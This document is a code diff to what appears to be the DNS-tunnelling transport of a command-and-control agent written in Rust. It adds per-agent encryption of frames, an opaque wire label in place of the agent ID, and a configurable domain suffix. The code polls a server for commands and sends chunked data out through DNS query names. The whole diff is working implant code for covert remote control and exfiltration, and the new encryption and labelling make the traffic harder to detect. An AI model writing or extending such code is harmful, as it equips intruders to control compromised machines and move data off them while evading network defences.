@@ -11,7 +11,34 @@ use tokio::sync::mpsc;
 
 use crate::{hello_value, route_incoming, Runtime};
 
-pub(crate) async fn run(rt: Arc<Runtime>, server: String) {
+/// Wire identity for this agent: an opaque label plus the per-agent key.
+pub struct Options {
+    pub label: Option<String>,
+    pub key: Option<[u8; 32]>,
+    pub suffix: String,
+}
+
+impl Options {
+    fn label(&self, agent: &str) -> String {
+        self.label.clone().unwrap_or_else(|| agent.to_string())
+    }
+
+    fn seal(&self, plain: &[u8]) -> Vec<u8> {
+        match &self.key {
+            Some(key) => c2_protocol::seal::seal(key, plain),
+            None => plain.to_vec(),
+        }
+    }
+
+    fn open(&self, sealed: &[u8]) -> Option<Vec<u8>> {
+        match &self.key {
+            Some(key) => c2_protocol::seal::open(key, sealed),
+            None => Some(sealed.to_vec()),
+        }
+    }
+}
+
+pub(crate) async fn run(rt: Arc<Runtime>, server: String, options: Arc<Options>) {
     let socket = match UdpSocket::bind("0.0.0.0:0").await {
         Ok(socket) => Arc::new(socket),
         Err(error) => {
@@ -26,19 +53,22 @@ pub(crate) async fn run(rt: Arc<Runtime>, server: String) {
     {
         let socket = socket.clone();
         let server = server.clone();
-        let agent = rt.agent_id.clone();
+        let options = options.clone();
         let hello = hello_value(&rt);
+        let agent_id = rt.agent_id.clone();
         tokio::spawn(async move {
-            send_frame(&socket, &server, &agent, &hello).await;
+            let label = options.label(&agent_id);
+            send_frame(&socket, &server, &label, &options, &hello).await;
             while let Some(value) = rx.recv().await {
-                send_frame(&socket, &server, &agent, &value).await;
+                send_frame(&socket, &server, &label, &options, &value).await;
             }
         });
     }
 
     let mut reassembler = Reassembler::new();
+    let label = options.label(&rt.agent_id);
     loop {
-        let name = poll_name(&rt.agent_id);
+        let name = poll_name(&label, &options.suffix);
         let query_id = rand::random::<u16>();
         let packet = build_query(query_id, &name);
         if let Err(error) = socket.send_to(&packet, server.as_str()).await {
@@ -65,9 +95,13 @@ pub(crate) async fn run(rt: Arc<Runtime>, server: String) {
                 continue;
             }
             for text in texts {
-                match reassembler.accept(&text) {
+                match reassembler.accept_bytes(&text) {
                     Ok(Some(frame)) => {
-                        if let Ok(value) = serde_json::from_str::<Value>(&frame) {
+                        let Some(plain) = options.open(&frame) else {
+                            tracing::debug!("dns frame failed to open");
+                            continue;
+                        };
+                        if let Ok(value) = serde_json::from_slice::<Value>(&plain) {
                             route_incoming(&rt, &value);
                         }
                     }
@@ -82,13 +116,20 @@ pub(crate) async fn run(rt: Arc<Runtime>, server: String) {
     }
 }
 
-async fn send_frame(socket: &UdpSocket, server: &str, agent: &str, value: &Value) {
+async fn send_frame(
+    socket: &UdpSocket,
+    server: &str,
+    label: &str,
+    options: &Options,
+    value: &Value,
+) {
     let payload = value.to_string();
     let frame_id = format!("{:08x}", rand::random::<u32>());
-    let bytes = payload.as_bytes();
+    let sealed = options.seal(payload.as_bytes());
+    let bytes = sealed.as_slice();
 
     if bytes.is_empty() {
-        let name = send_name(&frame_id, 0, 1, b"", agent);
+        let name = send_name(&frame_id, 0, 1, b"", label, &options.suffix);
         let packet = build_query(rand::random::<u16>(), &name);
         let _ = socket.send_to(&packet, server).await;
         return;
@@ -96,7 +137,7 @@ async fn send_frame(socket: &UdpSocket, server: &str, agent: &str, value: &Value
 
     let total = bytes.len().div_ceil(MAX_CHUNK);
     for (seq, chunk) in bytes.chunks(MAX_CHUNK).enumerate() {
-        let name = send_name(&frame_id, seq, total, chunk, agent);
+        let name = send_name(&frame_id, seq, total, chunk, label, &options.suffix);
         let packet = build_query(rand::random::<u16>(), &name);
         // UDP: duplicate once; the server ignores repeats.
         let _ = socket.send_to(&packet, server).await;
